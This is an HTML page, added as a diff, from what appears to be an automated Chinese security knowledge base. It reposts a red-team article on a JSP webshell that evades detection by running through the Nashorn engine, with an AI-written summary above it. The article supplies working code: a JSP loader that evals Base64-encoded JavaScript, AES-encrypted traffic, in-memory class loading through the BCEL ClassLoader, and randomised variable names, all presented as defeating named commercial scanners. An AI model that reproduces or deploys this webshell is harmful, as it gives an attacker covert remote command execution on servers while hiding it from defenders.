@@ -1,0 +1,280 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>基于 Nashorn 引擎的 JSP Webshell 免杀研究 - 安全知识库</title>
+    <style>
+        :root {
+            --primary: #2196f3;
+            --primary-dark: #1976d2;
+            --accent: #00bcd4;
+            --bg: #f5f7fa;
+            --card-bg: #ffffff;
+            --text: #333;
+            --text-light: #666;
+            --border: #e0e0e0;
+            --tag-bg: #e3f2fd;
+            --tag-text: #1565c0;
+            --danger: #f44336;
+        }
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, "Helvetica Neue", Arial, "PingFang SC", "Microsoft YaHei", sans-serif;
+            background: var(--bg);
+            color: var(--text);
+            line-height: 1.6;
+        }
+        /* 顶部横幅 */
+        .hero {
+            background: linear-gradient(135deg, var(--primary), var(--accent));
+            color: #fff;
+            padding: 60px 20px 40px;
+            text-align: center;
+            box-shadow: 0 4px 20px rgba(0,0,0,.15);
+        }
+        .hero h1 { font-size: 2.4em; margin-bottom: 10px; }
+        .hero p { font-size: 1.1em; opacity: .9; }
+        .hero .stats { margin-top: 20px; display: flex; justify-content: center; gap: 30px; flex-wrap: wrap; }
+        .hero .stat { text-align: center; }
+        .hero .stat .num { font-size: 2em; font-weight: 700; }
+        .hero .stat .label { font-size: .85em; opacity: .85; }
+        /* 导航/筛选 */
+        .toolbar {
+            background: var(--card-bg);
+            padding: 15px 20px;
+            border-bottom: 1px solid var(--border);
+            position: sticky; top: 0; z-index: 100;
+            box-shadow: 0 2px 8px rgba(0,0,0,.06);
+        }
+        .toolbar-inner {
+            max-width: 1200px; margin: 0 auto;
+            display: flex; gap: 12px; align-items: center; flex-wrap: wrap;
+        }
+        .toolbar input[type="text"] {
+            flex: 1; min-width: 200px;
+            padding: 8px 14px; border: 1px solid var(--border);
+            border-radius: 20px; font-size: .95em; outline: none;
+        }
+        .toolbar input[type="text"]:focus { border-color: var(--primary); }
+        .toolbar select {
+            padding: 8px 12px; border: 1px solid var(--border);
+            border-radius: 20px; background: #fff; cursor: pointer; font-size: .9em;
+        }
+        /* 标签云 */
+        .tag-cloud {
+            max-width: 1200px; margin: 20px auto; padding: 0 20px;
+            display: flex; gap: 10px; flex-wrap: wrap; justify-content: center;
+        }
+        .tag-cloud a {
+            padding: 5px 14px; background: var(--tag-bg); color: var(--tag-text);
+            border-radius: 15px; text-decoration: none; font-size: .85em;
+            transition: .2s;
+        }
+        .tag-cloud a:hover { background: var(--primary); color: #fff; }
+        .tag-cloud a .count { opacity: .6; font-size: .85em; }
+        /* 文章列表 */
+        .container { max-width: 1200px; margin: 0 auto; padding: 20px; }
+        .article-grid {
+            display: grid; grid-template-columns: repeat(auto-fill, minmax(340px, 1fr));
+            gap: 20px;
+        }
+        .card {
+            background: var(--card-bg); border-radius: 12px; overflow: hidden;
+            box-shadow: 0 2px 12px rgba(0,0,0,.08); transition: .25s;
+            display: flex; flex-direction: column;
+        }
+        .card:hover { transform: translateY(-4px); box-shadow: 0 8px 24px rgba(0,0,0,.12); }
+        .card-banner { width: 100%; height: 170px; object-fit: cover; background: linear-gradient(135deg,#eceff1,#cfd8dc); }
+        .card-body { padding: 16px 18px; flex: 1; display: flex; flex-direction: column; }
+        .card-meta { font-size: .8em; color: var(--text-light); margin-bottom: 8px; }
+        .card-meta .site-badge {
+            display: inline-block; padding: 2px 8px; border-radius: 10px;
+            background: var(--tag-bg); color: var(--tag-text); margin-right: 8px; font-weight: 600;
+        }
+        .card-title { font-size: 1.05em; font-weight: 600; margin-bottom: 8px; line-height: 1.4; }
+        .card-title a { color: var(--text); text-decoration: none; }
+        .card-title a:hover { color: var(--primary); }
+        .card-summary { font-size: .88em; color: var(--text-light); flex: 1; }
+        .card-tags { margin-top: 10px; display: flex; gap: 6px; flex-wrap: wrap; }
+        .card-tag {
+            padding: 2px 10px; border-radius: 12px; font-size: .75em;
+            background: var(--tag-bg); color: var(--tag-text);
+        }
+        .card-tag.unmatched { background: #fff3e0; color: #e65100; }
+        .card-footer { margin-top: 12px; display: flex; justify-content: space-between; align-items: center; }
+        .card-footer a.read { color: var(--primary); text-decoration: none; font-size: .85em; font-weight: 600; }
+        .card-footer a.read:hover { text-decoration: underline; }
+        /* 单文章详情 */
+        .detail { max-width: 860px; margin: 0 auto; padding: 30px 20px 60px; }
+        .detail h1 { margin-bottom: 12px; line-height: 1.3; }
+        .detail .meta { color: var(--text-light); margin-bottom: 24px; font-size: .9em; }
+        .detail .analysis {
+            background: var(--card-bg); border-radius: 12px; padding: 24px 28px;
+            box-shadow: 0 2px 12px rgba(0,0,0,.06); white-space: pre-wrap;
+            line-height: 1.8; font-size: .95em;
+        }
+        .detail .section-title { margin: 20px 0 10px; font-size: 1.1em; color: var(--primary-dark); }
+        .back-link { color: var(--primary); text-decoration: none; margin-bottom: 20px; display: inline-block; }
+        .back-link:hover { text-decoration: underline; }
+        .empty { text-align: center; padding: 60px 20px; color: var(--text-light); }
+        footer { text-align: center; padding: 30px; color: var(--text-light); font-size: .85em; }
+        @media (max-width: 600px) {
+            .hero h1 { font-size: 1.6em; }
+            .article-grid { grid-template-columns: 1fr; }
+        }
+    </style>
+</head>
+<body>
+    <div class="hero">
+        <h1>📡 安全知识库</h1>
+        <p>技术博客文章 AI 分析与可视化收集</p>
+    </div>
+<div class="detail">
+    <a class="back-link" href="../index.html">← 返回列表</a>
+    <h1>基于 Nashorn 引擎的 JSP Webshell 免杀研究</h1>
+    <div class="meta">
+        <span class="site-badge" style="display:inline-block;padding:2px 8px;border-radius:10px;background:#e3f2fd;color:#1565c0;font-weight:600;">xz</span>
+        发布日期：2026-01-17
+ · 作者：yerts · <a href="https://xz.aliyun.com/news/91259" target="_blank" rel="noopener" style="color:#2196f3;">查看原文 ↗</a>    </div>
+
+    <div style="margin-bottom:16px;">
+        <strong>原始标签：</strong>
+        <span style="padding:2px 8px;background:#f5f5f5;border-radius:8px;font-size:.8em;margin:2px;">渗透测试</span>
+    </div>
+
+    <div style="margin-bottom:20px;">
+        <strong>AI 匹配标签：</strong>
+        <div class="tag-group" style="margin-top:8px;">
+            <span class="card-tag" style="display:inline-block;padding:4px 12px;border-radius:12px;font-size:.9em;background:#e3f2fd;color:#1565c0;">主机安全</span>：防御规避        </div>
+    </div>
+
+    <h2 class="section-title">📋 AI 分析报告</h2>
+    <div class="analysis">攻击事件背景：本文并非真实攻击事件报告，而是一篇面向红队/渗透测试场景的 JSP Webshell 免杀技术研究文章（原始标签为渗透测试），发布于 2026-01-17。文章针对 Java Web 环境下 Webshell 易被查杀的问题，提出基于 JDK 8 Nashorn JavaScript 引擎的免杀方案，并实测通过河马、微步在线、阿里云等主流检测引擎。
+
+攻击原理：
+1. Nashorn 引擎特性利用：Nashorn 是 JDK 8 引入的 JavaScript 引擎（JDK 15 后移除），允许在 Java 程序中执行 JS 代码，并通过 Java.type() 访问任意 Java 类，形成&#34;JSP(Java) 调 JS、JS 再回调 Java&#34;的双层执行链，使恶意语义脱离 Java 层。
+2. 逻辑分离与编码隐藏：JSP 外壳仅保留 ScriptEngine 初始化、request/response/session 对象注入及 Base64 解码逻辑，真正的恶意逻辑（AES 解密、BCEL 类加载、命令执行）全部封装在 Base64 编码的 JavaScript 字符串中。
+3. BCEL 动态字节码加载：利用 JDK 内置的 com.sun.org.apache.bcel.internal.classfile.Utility 将 Payload 字节码编码为 $$BCEL$$ 格式字符串，经 com.sun.org.apache.bcel.internal.util.ClassLoader 在内存中直接加载为 Class 对象，无需在磁盘落地 .class 文件。
+4. AES 加密信道：客户端与 Webshell 协商 AES 密钥，请求体加密传输、执行结果加密回传，规避网络流量侧检测。
+5. 随机化混淆：每次生成的 Webshell 变量名随机（如 _a3c8f、_b2d5g7m），破坏基于固定变量名的静态签名匹配。
+
+攻击详情（运行流程）：
+- 首次请求：客户端发送 AES 加密的 Payload 字节码，Webshell 解密后经 BCEL 加载为 Class 对象并缓存至 session 属性；
+- 后续请求：从 session 取出 Payload 类并实例化，通过 equals/toString 方法链依次传入解密后的请求数据、ByteArrayOutputStream 输出流及 request 对象，触发命令执行，结果经 AES 加密后回传客户端。
+
+攻击特征（检测规避要点）：
+- 静态特征规避：Runtime.exec、ClassLoader、ProcessBuilder 等高危 API 不以明文出现在 JSP 文件中，全部隐藏于 Base64 编码的 JS 层；
+- 行为特征规避：以 BCEL ClassLoader 替代常规 ClassLoader，改变类加载行为特征；
+- 语义分析绕过：恶意逻辑位于 JavaScript 层而非 Java 层，绕过针对 Java 语义的静态分析引擎；
+- 变量名随机化且整体结构无固定模式，导致基于签名/模式匹配的查杀失效；
+- Payload 类缓存于 session（内存态），减少重复加载行为；
+- 实测通过河马、微步在线、阿里云三类 Webshell 检测引擎的查杀。</div>
+    <p style="margin-top:10px;color:#999;font-size:.8em;">分析时间：2026-12-20T00:25:26</p>
+
+    <h2 class="section-title">📄 文章正文</h2>
+    <div class="analysis" style="white-space:pre-wrap;">技术原理
+2.1 Nashorn 引擎简介
+Nashorn 是 JDK 8 引入的 JavaScript 引擎（JDK 15 后被移除），它允许在 Java 程序中执行 JavaScript 代码，并且可以通过 Java.type() 方法访问任意 Java 类。
+ScriptEngine engine = new ScriptEngineManager().getEngineByName(&#34;js&#34;);
+engine.eval(&#34;var Runtime = Java.type(&#39;java.lang.Runtime&#39;);&#34;);
+2.2 绕过思路
+核心思想：
+JSP 文件只包含 ScriptEngine 初始化代码
+真正的恶意逻辑存放在 Base64 编码的 JavaScript 代码中
+JavaScript 中使用 BCEL ClassLoader 动态加载字节码
+变量名随机混淆，每次生成不同
+实现方案
+3.1 JSP 外壳代码
+生成的 JSP 文件非常简洁，只有一行核心逻辑：
+&lt;%@ page import=&#34;javax.script.*&#34; %&gt;
+&lt;%
+try{
+    String _code = new String(java.util.Base64.getDecoder().decode(&#34;BASE64编码的JS代码&#34;));
+    ScriptEngine _engine = new ScriptEngineManager().getEngineByName(&#34;js&#34;);
+    _engine.put(&#34;request&#34;, request);
+    _engine.put(&#34;response&#34;, response);
+    _engine.put(&#34;session&#34;, session);
+    _engine.eval(_code);
+}catch(Exception e){}
+%&gt;
+3.2 JavaScript 核心逻辑
+Base64 解码后的 JavaScript 代码：
+// AES密钥（与客户端协商）
+var key = &#39;your_secret_key_&#39;;
+
+// 导入Java类
+var Cipher = Java.type(&#39;javax.crypto.Cipher&#39;);
+var SecretKeySpec = Java.type(&#39;javax.crypto.spec.SecretKeySpec&#39;);
+var ByteArrayOutputStream = Java.type(&#39;java.io.ByteArrayOutputStream&#39;);
+
+// AES加解密函数
+function enc(data, mode) {
+    var c = Cipher.getInstance(&#39;AES&#39;);
+    var k = new SecretKeySpec(new java.lang.String(key).getBytes(), &#39;AES&#39;);
+    c.init(mode ? 1 : 2, k);  // 1=加密, 2=解密
+    return c.doFinal(data);
+}
+
+// BCEL动态类加载
+function loadClass(bytes) {
+    var Utility = Java.type(&#39;com.sun.org.apache.bcel.internal.classfile.Utility&#39;);
+    var BCELLoader = Java.type(&#39;com.sun.org.apache.bcel.internal.util.ClassLoader&#39;);
+    var encoded = &#39;$$BCEL$$&#39; + Utility.encode(bytes, true);
+    return java.lang.Class.forName(encoded, true, new BCELLoader());
+}
+
+// 主逻辑：读取请求 -&gt; 解密 -&gt; 加载执行
+var len = parseInt(request.getHeader(&#39;Content-Length&#39;));
+var data = java.lang.reflect.Array.newInstance(java.lang.Byte.TYPE, len);
+var ins = request.getInputStream();
+var n = 0;
+while ((n += ins.read(data, n, len)) &lt; len);
+data = enc(data, false);  // AES解密
+
+// 首次请求：缓存Payload类
+if (session.getAttribute(&#39;payload&#39;) == null) {
+    session.setAttribute(&#39;payload&#39;, loadClass(data));
+} else {
+    // 后续请求：执行命令
+    var cls = session.getAttribute(&#39;payload&#39;);
+    var obj = cls.newInstance();
+    var out = new ByteArrayOutputStream();
+    obj.equals(data);
+    obj.equals(out);
+    obj.equals(request);
+    obj.toString();
+    response.getOutputStream().write(enc(out.toByteArray(), true));
+}
+3.3 变量名混淆
+每次生成的 Webshell 变量名都是随机的：
+private static String generateO0Var() {
+    Random rand = new Random();
+    StringBuilder sb = new StringBuilder(&#34;_&#34;);
+    char[] chars = {&#39;a&#39;,&#39;b&#39;,&#39;c&#39;,&#39;d&#39;,&#39;e&#39;,&#39;f&#39;,&#39;g&#39;,&#39;h&#39;,&#39;i&#39;,&#39;j&#39;,&#39;k&#39;,&#39;l&#39;,&#39;m&#39;,&#39;n&#39;,&#39;o&#39;,&#39;p&#39;};
+    sb.append(chars[rand.nextInt(chars.length)]);
+    int len = 4 + rand.nextInt(4);
+    for (int i = 0; i &lt; len; i++) {
+        sb.append(rand.nextBoolean() ? chars[rand.nextInt(chars.length)] : rand.nextInt(10));
+    }
+    return sb.toString();
+}
+生成效果如 _a3c8f、_b2d5g7m、_c9h1k 等。
+​
+免杀分析
+4.1 静态特征规避
+特征点
+传统 Webshell
+本方案
+Runtime.exec
+明文出现
+隐藏在 JS 中
+ClassLoader
+明文出现
+使用 BCEL 替
+...(正文已截断，完整内容请查看原文)</div>
+</div>
+    <footer>
+        由知识收集程序自动生成 · 数据来源：xz    </footer>
+</body>
+</html>
